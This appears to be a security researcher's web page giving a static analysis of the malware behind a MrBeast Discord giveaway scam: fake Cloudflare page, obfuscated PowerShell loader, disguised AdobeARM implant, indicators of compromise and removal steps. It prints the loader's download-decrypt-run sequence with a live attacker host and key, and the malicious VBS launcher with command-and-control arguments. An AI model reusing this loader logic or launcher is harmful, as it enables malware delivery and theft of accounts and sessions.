@@ -1,0 +1,522 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MrBeast Discord Scam Analysis: Fake Cloudflare, PowerShell Loader, AdobeARM Implant | Pace1337</title>
+<meta name="description" content="Static analysis of the MrBeast Discord scam chain: fake Cloudflare page, ClickFix PowerShell loader S836.ps1, unsigned AdobeARM implant in AppData, Startup persistence, hashes and indicators of compromise.">
+<meta name="robots" content="index, follow">
+<meta name="author" content="Pace1337">
+<link rel="canonical" href="https://pace1337.github.io/MrBeast-Discord-Scam-Remover/mrbeast-discord-scam-analysis.html">
+<meta property="og:type" content="article">
+<meta property="og:title" content="MrBeast Discord Scam Analysis: Fake Cloudflare, PowerShell Loader, AdobeARM Implant">
+<meta property="og:description" content="A single-host analysis of the malware behind the MrBeast Discord giveaway scam: the loader, the implant, the Startup persistence, hashes and indicators of compromise.">
+<meta property="og:url" content="https://pace1337.github.io/MrBeast-Discord-Scam-Remover/mrbeast-discord-scam-analysis.html">
+<meta property="og:site_name" content="MrBeast Discord Scam Remover">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:title" content="MrBeast Discord Scam Analysis">
+<meta name="twitter:description" content="How the fake Cloudflare page, the S836.ps1 loader and the AdobeARM implant fit together. Hashes, timeline and IoCs.">
+<link rel="stylesheet" href="site.css">
+</head>
+<body>
+
+<header>
+  <div class="wrap brand">
+    <span class="dot" aria-hidden="true"></span>
+    <span><a href="index.html" style="color:inherit">MrBeast Discord Scam Remover</a></span>
+    <span class="tag">Windows 10/11 · free · by Pace1337</span>
+  </div>
+</header>
+
+<main class="wrap">
+
+  <p class="breadcrumb"><a href="index.html">Home</a> / Full analysis</p>
+  <p class="eyebrow">MrBeast giveaway malware · technical report</p>
+  <h1>MrBeast Discord scam analysis: fake Cloudflare → PowerShell loader → AdobeARM implant</h1>
+
+  <p class="lead">
+    A single-host analysis of the malware behind the MrBeast Discord giveaway
+    scam, and of the ClickFix-style chain that delivers it.
+  </p>
+
+  <div class="actions">
+    <a class="btn btn-primary" href="https://github.com/Pace1337/MrBeast-Discord-Scam-Remover/releases/latest">Download the remover</a>
+    <a class="btn btn-ghost" href="remove-mrbeast-discord-scam.html">Step-by-step removal guide</a>
+  </div>
+  <p class="meta">By <a href="https://github.com/Pace1337">Pace1337</a> · Published <time datetime="2026-12-14">December 14, 2026</time> · Updated <time datetime="2026-12-16">December 16, 2026</time> · Static analysis only, no sample executed</p>
+
+  <p class="note">
+    Date of infection: <strong>2026-12-13</strong>. Analysis: static only, no
+    execution of the sample. The removal tool in this repository automates the
+    checks and the cleanup described below.
+  </p>
+
+  <section>
+    <h2>Summary</h2>
+    <p>
+      A fake Cloudflare “verify you are human” page asked for Win+R and a paste.
+      The pasted command downloaded a 581 KB obfuscated PowerShell script, which
+      displayed a second fake Cloudflare window and then fetched AES-256
+      encrypted shellcode from a remote host, decrypting and running it in
+      memory.
+    </p>
+    <p>
+      One minute later the payload wrote a 5.9 MB unsigned executable to disk,
+      disguised as Adobe ARM, and created persistence through the user's Startup
+      folder: a shortcut to <code>wscript.exe</code>, a VBS launcher, and a copy
+      of the executable under <code>%APPDATA%\Adobe\ARM</code>.
+    </p>
+    <p>
+      The implant executed twice, ten hours apart. The second run happened at
+      logon, which is the part that turns a single mistake into an incident.
+    </p>
+    <p>
+      No registry Run key, scheduled task or service was used. That is why a
+      standard autorun review returns clean on an infected machine.
+    </p>
+  </section>
+
+  <section>
+    <h2>Timeline</h2>
+    <p>All times local, 2026-12-13.</p>
+    <div class="table-scroll">
+      <table class="table">
+        <thead>
+          <tr><th>Time</th><th>Event</th><th>Evidence</th></tr>
+        </thead>
+        <tbody>
+          <tr><td>11:41:22</td><td><code>curl.exe</code> downloads <code>S836.ps1</code></td><td>Prefetch <code>CURL.EXE-*.pf</code>, file timestamps</td></tr>
+          <tr><td>11:41:22</td><td><code>curandle.txt</code> written with the launch command</td><td>file content</td></tr>
+          <tr><td>11:42:26</td><td>Stage-2 executable dropped in <code>%TEMP%</code></td><td>file timestamp</td></tr>
+          <tr><td>11:42:35</td><td>Copy in <code>%APPDATA%\Adobe\ARM</code>, VBS and Startup shortcut created</td><td>timestamps</td></tr>
+          <tr><td>11:42:36</td><td>Stage-2 executable executed</td><td>Prefetch <code>PP3MLUDAPC...EX-*.pf</code></td></tr>
+          <tr><td>22:09:23</td><td>Executed again at logon through <code>wscript.exe</code></td><td>BAM registry</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <p>
+      The gap matters. Between the two executions the machine was rebooted at
+      least once, and the persistence survived it.
+    </p>
+  </section>
+
+  <section>
+    <h2>Stage 1: the PowerShell loader</h2>
+    <pre>Path    : %TEMP%\S836.ps1
+Size    : 581,335 bytes
+SHA-256 : BF90FD5B423AF3520413B5D6683839D98445535D15045E9C8966C858B8060B12</pre>
+    <p>
+      The file is obfuscated with a word dictionary: 20 English words, two words
+      per byte, combined arithmetically to rebuild the original bytes. The
+      result reads like prose and contains about 25 KB of real script.
+    </p>
+    <p>
+      Execution is in memory. The decoded text is turned into a script block with
+      <code>ScriptBlock::Create</code> and invoked through a delegate, so the
+      second stage never appears as a file.
+    </p>
+
+    <h3>What the decoded script does</h3>
+    <p>
+      It builds a WPF window titled <code>CloudTrust Auth</code>, styled like
+      Cloudflare, with a progress bar and a <strong>Verify</strong> button. The
+      victim is asked to verify themselves a second time, which is a neat piece
+      of design: the first verification was the command paste, the second is a
+      button click that starts the actual download.
+    </p>
+    <p>On click:</p>
+    <pre>1. WebClient.DownloadData("http://85.234.100.31/yrjrs/sjrhsd.bba")
+2. first 16 bytes of the response = AES-CBC IV
+3. remainder decrypted with AES-256-CBC
+4. key (base64): z+KwpDfalNDSM7Hxo8QS0DVUL1mJrMHVk8ViLqR/rOA=
+5. VirtualAlloc with RWX protection, copy shellcode, CreateThread
+6. console hidden via GetConsoleWindow → GetAncestor → ShowWindow(SW_HIDE)
+7. while($true){ Start-Sleep -Seconds 30 } to keep the process alive</pre>
+    <p>
+      The P/Invoke class is named <code>TR1991</code>. The same class name,
+      window title, URI pattern, size range and encoding scheme appear in public
+      reporting on the ClickFix loader referred to as <strong>Operation
+      CloudFix</strong>. Loader filenames follow
+      <code>%TEMP%\[A-Z]\d{3}.ps1</code>; reported examples include
+      <code>Z696.ps1</code> and <code>Z797.ps1</code>, this one was
+      <code>S836.ps1</code>.
+    </p>
+
+    <h3>Cleanup consequence</h3>
+    <p>
+      The <code>.bba</code> payload never touches the filesystem. There is no
+      file to delete for this stage, no path to check, and nothing for a
+      file-based scanner to quarantine. It lives in the memory of the process
+      that loaded it and disappears when that process ends.
+    </p>
+  </section>
+
+  <section>
+    <h2>Stage 2: the payload</h2>
+    <pre>Path    : %TEMP%\PP3mLuDaPc1Twq0meZs0FZ7RTP.exe
+Size    : 5,938,176 bytes
+SHA-256 : 732CB4ED71E84810C4EFFC9AD84734B67AF0D590E217EDE06C710E7B79200F46</pre>
+    <p>
+      Native x64, unsigned, compile timestamp
+      <code>2026-12-12 20:13:48 UTC</code>.
+    </p>
+
+    <h3>Metadata</h3>
+    <p>The version resource is fabricated:</p>
+    <table class="table">
+      <thead>
+        <tr><th>Field</th><th>Value</th></tr>
+      </thead>
+      <tbody>
+        <tr><td>FileDescription</td><td>Resource Hacker Setup</td></tr>
+        <tr><td>CompanyName</td><td>Google LLC</td></tr>
+        <tr><td>ProductName</td><td>Resource Hacker Setup</td></tr>
+        <tr><td>OriginalFilename</td><td><code>cleanmgr.exe</code></td></tr>
+        <tr><td>InternalName</td><td><code>cleanmgr</code></td></tr>
+      </tbody>
+    </table>
+    <p>
+      Enough to survive a casual look in Task Manager, not enough to survive
+      <code>Get-AuthenticodeSignature</code>.
+    </p>
+
+    <h3>Imports</h3>
+    <p>
+      Only <code>kernel32</code>, <code>user32</code>, <code>ole32</code>,
+      <code>shlwapi</code> and <code>shell32</code>. No <code>ws2_32</code>, no
+      <code>wininet</code>, no <code>winhttp</code>, despite the binary being
+      clearly network-capable. The network functions are resolved at runtime,
+      which keeps the static import table unremarkable and defeats simple
+      API-based detection.
+    </p>
+
+    <h3>Resources</h3>
+    <p>
+      The resource directory is ordinary: icons, string tables, an icon group,
+      version information, a manifest. The exception is one <code>RCDATA</code>
+      entry of exactly 3,145,728 bytes.
+    </p>
+    <p>That entry begins with:</p>
+    <pre>; Application resource data
+; generated for ui
+
+&lt;layout&gt;
+  &lt;window width="385" height="1068" visible="false" /&gt;</pre>
+    <p>
+      followed by structured-looking numbers and random binary data. It has no
+      function. Its only purpose is to inflate the binary and waste the time of
+      anyone opening it expecting an embedded payload.
+    </p>
+
+    <h3>Strings</h3>
+    <pre>Connection established to %s:%d
+Socket is connected
+Connection reset by peer</pre>
+    <p>
+      A socket client. An implant or RAT, not a miner and not ransomware.
+    </p>
+  </section>
+
+  <section>
+    <h2>Persistence</h2>
+    <p>Created in the same minute as the drop.</p>
+
+    <h3>Copy</h3>
+    <p>
+      <code>%APPDATA%\Adobe\ARM\AdobeARM.exe</code> is byte-identical to the
+      file in <code>%TEMP%</code>. Same size, same SHA-256.
+    </p>
+
+    <h3>Launcher</h3>
+    <p><code>%APPDATA%\Adobe\ARM\AdobeARM.vbs</code>, 268 bytes:</p>
+    <pre>Set ju = CreateObject("Wscript."+"Shell")
+ju.CurrentDirectory = "C:\Users\&lt;user&gt;\AppData\Roaming\Adobe\ARM"
+ju.Exec """C:\Users\&lt;user&gt;\AppData\Roaming\Adobe\ARM\AdobeARM.exe 68.164.4.84 123 81.127.234.248:d851bbe88dacb9e1aac1e956dde457d5 21101 XMZaapKW HuJnn4Je"</pre>
+    <p>
+      The <code>"Wscript."+"Shell"</code> concatenation is a trivial attempt to
+      avoid string matching. It costs nothing and defeats rules that look for
+      the literal.
+    </p>
+    <p>The command line carries two endpoints and several identifiers:</p>
+    <pre>68.164.4.84                       port 123
+81.127.234.248:&lt;32 hex chars&gt;     port 21101
+XMZaapKW  HuJnn4Je                two 8-character strings</pre>
+    <p>
+      Without execution I can describe the structure but not assign a certain
+      role to each field. It is consistent with a primary and a fallback
+      endpoint, a campaign or key identifier, and two short instance
+      identifiers. Anyone who has run this family in a lab will recognise the
+      format better than I can.
+    </p>
+
+    <h3>Startup shortcut</h3>
+    <p><code>%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\AdobeARM.lnk</code></p>
+    <ul>
+      <li>Target: <code>C:\Windows\System32\wscript.exe</code></li>
+      <li>Arguments: the VBS path</li>
+      <li>Icon: <code>imageres.dll,81</code></li>
+      <li>Description: <code>AdobeARM</code></li>
+    </ul>
+
+    <h3>The chain</h3>
+    <pre>Startup folder → wscript.exe → AdobeARM.vbs → AdobeARM.exe &lt;C2 arguments&gt;</pre>
+    <p>
+      There is no Run key, no RunOnce entry, no scheduled task, no service and
+      no WMI subscription. This is why a standard autorun review returns clean.
+    </p>
+    <p>
+      A check that requires no tools: legitimate Adobe ARM is installed under
+      <code>Program Files</code>. A copy at
+      <code>%APPDATA%\Adobe\ARM\AdobeARM.exe</code> is not legitimate, regardless
+      of what the version tab says.
+    </p>
+  </section>
+
+  <section>
+    <h2>Why this is the MrBeast / Discord scam</h2>
+    <p>
+      This chain is one of the mechanisms behind the “MrBeast $2,500 giveaway”
+      and “free crypto casino credits” messages circulating on Discord.
+    </p>
+    <ol>
+      <li>The fake verification page causes the victim to run the loader.</li>
+      <li>The implant collects Discord tokens, browser cookies and saved passwords, Steam sessions and wallet data. Session cookies are the priority, because a valid cookie bypasses 2FA.</li>
+      <li>The attacker reuses the existing session. No password change and no MFA prompt occurs, because from the service's perspective the session is legitimate.</li>
+      <li>The compromised account sends the same lure to the victim's contacts, from an account they recognise.</li>
+      <li>The cycle repeats.</li>
+    </ol>
+    <p>
+      The messages look credible because they are not sent by impersonators.
+      They are sent from real infected machines using real sessions.
+    </p>
+    <p>
+      The same infrastructure supports the “free Nitro”, “vote for my team” and
+      “check this clip” variants. The lure changes; the page and the token theft
+      do not.
+    </p>
+  </section>
+
+  <section>
+    <h2>Indicators of compromise</h2>
+
+    <h3>Files</h3>
+    <pre>%TEMP%\S836.ps1
+%TEMP%\PP3mLuDaPc1Twq0meZs0FZ7RTP.exe
+%TEMP%\curandle.txt
+%APPDATA%\Adobe\ARM\AdobeARM.exe
+%APPDATA%\Adobe\ARM\AdobeARM.vbs
+%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\AdobeARM.lnk</pre>
+
+    <h3>Hashes</h3>
+    <pre>BF90FD5B423AF3520413B5D6683839D98445535D15045E9C8966C858B8060B12  S836.ps1
+732CB4ED71E84810C4EFFC9AD84734B67AF0D590E217EDE06C710E7B79200F46  stage 2 / AdobeARM.exe
+17EE0D0015B14D44F2220E7C47F1198DF199F4A40C3CB62B9CE4803221505AB7  AdobeARM.vbs
+98750C970207C7E1AB191DB617A13CEF6FE6685B94F241BDC20108F3B78280F6  Startup shortcut</pre>
+
+    <h3>Network</h3>
+    <pre>http://85.234.100.31/yrjrs/sjrhsd.bba
+68.164.4.84:123
+81.127.234.248:21101</pre>
+    <p>
+      <code>81.127.234.248</code> belongs to Telecom Italia and is more likely a
+      compromised residential host than actor infrastructure.
+      <code>68.164.4.84</code> is US hosting (Megapath).
+    </p>
+
+    <h3>Configuration</h3>
+    <pre>AES-256-CBC key (base64): z+KwpDfalNDSM7Hxo8QS0DVUL1mJrMHVk8ViLqR/rOA=
+C2 argument, MD5-shaped : d851bbe88dacb9e1aac1e956dde457d5
+Two 8-character strings : XMZaapKW, HuJnn4Je</pre>
+
+    <h3>Host artefacts</h3>
+    <pre>Window title          : CloudTrust Auth
+P/Invoke class        : TR1991
+Loader name pattern   : %TEMP%\[A-Z]\d{3}.ps1
+Launcher file         : %TEMP%\curandle.txt</pre>
+
+    <h3>Execution traces</h3>
+    <pre>Prefetch : PP3MLUDAPC1TWQ0MEZS0FZ7RTP.EX-*.pf, CURL.EXE-*.pf
+BAM      : wscript.exe entry at 22:09:23</pre>
+    <p>
+      One additional file in <code>%TEMP%</code> named <code>tic.txt</code>, 774
+      bytes, binary in content, could not be attributed to this chain with
+      confidence. The remover leaves it alone.
+    </p>
+  </section>
+
+  <section>
+    <h2>Detection</h2>
+    <p>The commands below are read-only.</p>
+    <pre># Large or obfuscated PowerShell in Temp
+Get-ChildItem $env:TEMP -Filter *.ps1 -ErrorAction SilentlyContinue |
+  Where-Object Length -gt 300KB |
+  Select-Object FullName, Length, LastWriteTime
+
+# The launcher file written by this kit
+Test-Path "$env:TEMP\curandle.txt"
+
+# The fake Adobe ARM directory
+Get-ChildItem "$env:APPDATA\Adobe\ARM" -Force -ErrorAction SilentlyContinue
+
+# Startup folder
+Get-ChildItem "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup" -Force
+
+# Scheduled tasks worth reviewing
+Get-ScheduledTask | Where-Object {
+  ($_.Actions | ForEach-Object { "$($_.Execute) $($_.Arguments)" }) -match 'wscript|\.vbs|AdobeARM|AppData'
+} | Select-Object TaskName, TaskPath
+
+# WMI persistence
+Get-CimInstance -Namespace root\subscription -Class __EventFilter
+Get-CimInstance -Namespace root\subscription -Class CommandLineEventConsumer
+Get-CimInstance -Namespace root\subscription -Class __FilterToConsumerBinding</pre>
+    <p>
+      Or use the remover from the
+      <a href="https://github.com/Pace1337/MrBeast-Discord-Scam-Remover/releases/latest">releases page</a>:
+      extract the zip, double-click
+      <code>MrBeast-Discord-Scam-Remover.cmd</code>, read the findings and answer
+      <code>Y</code> to quarantine. There are no switches.
+    </p>
+  </section>
+
+  <section>
+    <h2>Removal</h2>
+    <p>
+      The repository tool runs this sequence with backups and a manifest. The
+      manual version is below, for reference and for machines where you cannot
+      run a script.
+    </p>
+    <p>Order: terminate, quarantine, verify, delete, reboot, verify again.</p>
+    <pre># 1. Terminate running instances
+Get-Process wscript,AdobeARM -ErrorAction SilentlyContinue | Stop-Process -Force
+
+# 2. Quarantine (move, do not delete yet)
+$q = "$env:USERPROFILE\Desktop\malware_quarantine"
+New-Item -ItemType Directory -Force -Path $q | Out-Null
+Move-Item "$env:TEMP\S836.ps1" $q -Force -ErrorAction SilentlyContinue
+Move-Item "$env:TEMP\PP3mLuDaPc1Twq0meZs0FZ7RTP.exe" $q -Force -ErrorAction SilentlyContinue
+Move-Item "$env:TEMP\curandle.txt" $q -Force -ErrorAction SilentlyContinue
+Move-Item "$env:APPDATA\Adobe\ARM\AdobeARM.exe" $q -Force -ErrorAction SilentlyContinue
+Move-Item "$env:APPDATA\Adobe\ARM\AdobeARM.vbs" $q -Force -ErrorAction SilentlyContinue
+Move-Item "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\AdobeARM.lnk" $q -Force -ErrorAction SilentlyContinue
+
+# 3. Delete after recording the hashes
+Remove-Item "$env:APPDATA\Adobe\ARM" -Recurse -Force -ErrorAction SilentlyContinue
+
+# 4. Verify
+Get-Process wscript,AdobeARM -ErrorAction SilentlyContinue
+Get-NetTCPConnection -ErrorAction SilentlyContinue |
+  Where-Object { $_.RemoteAddress -in @("68.164.4.84","81.127.234.248","85.234.100.31") }
+
+# 5. Reboot, then repeat the checks</pre>
+    <p>
+      When to reinstall rather than clean: unexplained persistence, autoruns
+      you cannot account for, or a payload that executed more than once. In this
+      case the implant ran twice with full user rights. At that point a
+      reinstall is the only defensible option. Back up documents, not
+      executables.
+    </p>
+  </section>
+
+  <section>
+    <h2>Credential rotation</h2>
+    <p>
+      Assume exposure of: browser passwords and cookies, the Discord token,
+      Steam session, wallet extensions and <code>wallet.dat</code>, SSH keys,
+      VPN profiles and cloud CLI tokens.
+    </p>
+    <p>Perform from a different device, in this order.</p>
+    <ol>
+      <li><strong>Email.</strong> It is the reset path for everything else.</li>
+      <li><strong>Discord.</strong> Password, 2FA, then Settings → Devices → Remove all. Review sent messages and notify contacts.</li>
+      <li><strong>Steam, banking, exchanges, VPN.</strong> Password and session revocation.</li>
+      <li><strong>Crypto.</strong> If a wallet extension was present, treat the seed as compromised. New wallet on a clean device, transfer funds, revoke approvals.</li>
+      <li><strong>Any other authenticated service.</strong> Log out all sessions.</li>
+    </ol>
+    <p>
+      A password change does not terminate an existing session. Revocation is
+      the step that matters.
+    </p>
+  </section>
+
+  <section>
+    <h2>Assessment and limitations</h2>
+    <p>
+      <strong>Verified on the host:</strong> files, sizes, hashes, paths,
+      timestamps, registry entries and network destinations.
+    </p>
+    <p>
+      <strong>Inference:</strong> the relationship to the CloudFix loader is
+      based on structural similarity, not on a shared sample. The final payload
+      has no public attribution that I could find, and its hash has no public
+      match.
+    </p>
+    <p>
+      <strong>Not established:</strong> what was exfiltrated, or whether
+      additional modules were delivered after the first execution. Both sessions
+      were long enough to allow it. Static inspection describes capabilities,
+      not actions.
+    </p>
+    <p>
+      <strong>Also not established:</strong> whether the page that served this
+      infection is still live. It was not revisited.
+    </p>
+  </section>
+
+  <section>
+    <h2>References</h2>
+    <ul>
+      <li>Public reporting on the ClickFix technique and the “Operation CloudFix” loader family.</li>
+      <li>Microsoft Security Blog, <em>Think before you ClickFix</em>.</li>
+      <li>Malwarebytes, reporting on fake verification pages used to deliver multiple malware families.</li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>Keep reading</h2>
+    <p>
+      <a href="remove-mrbeast-discord-scam.html">How to remove the MrBeast Discord scam malware</a> ·
+      <a href="adobearm-s836-removal.html">AdobeARM.exe, S836.ps1 and curandle.txt explained</a> ·
+      <a href="mrbeast-discord-scam-variants.html">Variants and detection limits</a> ·
+      <a href="https://github.com/Pace1337/MrBeast-Discord-Scam-Remover/releases/latest">Download the latest release</a>
+    </p>
+  </section>
+
+</main>
+
+<footer>
+  <div class="wrap">
+    <p>MrBeast Discord Scam Remover · MIT license · 2026 · maintained by <a href="https://github.com/Pace1337">Pace1337</a></p>
+    <p>The tool targets one malware family. It is not an antivirus and it cannot clean other infections or restore stolen credentials.</p>
+  </div>
+</footer>
+
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "Article",
+      "headline": "MrBeast Discord scam analysis: fake Cloudflare, PowerShell loader, AdobeARM implant",
+      "description": "Static analysis of the MrBeast Discord scam chain: fake Cloudflare page, ClickFix PowerShell loader S836.ps1, unsigned AdobeARM implant in AppData, Startup persistence, hashes and indicators of compromise.",
+      "datePublished": "2026-12-14",
+      "dateModified": "2026-12-16",
+      "inLanguage": "en",
+      "mainEntityOfPage": "https://pace1337.github.io/MrBeast-Discord-Scam-Remover/mrbeast-discord-scam-analysis.html",
+      "author": { "@type": "Person", "name": "Pace1337", "url": "https://github.com/Pace1337" },
+      "publisher": { "@type": "Person", "name": "Pace1337", "url": "https://github.com/Pace1337" },
+      "about": ["MrBeast Discord scam", "ClickFix", "PowerShell loader", "AdobeARM", "malware analysis"]
+    },
+    {
+      "@type": "BreadcrumbList",
+      "itemListElement": [
+        { "@type": "ListItem", "position": 1, "name": "Home", "item": "https://pace1337.github.io/MrBeast-Discord-Scam-Remover/" },
+        { "@type": "ListItem", "position": 2, "name": "Full analysis", "item": "https://pace1337.github.io/MrBeast-Discord-Scam-Remover/mrbeast-discord-scam-analysis.html" }
+      ]
+    }
+  ]
+}
+</script>
+
+</body>
+</html>
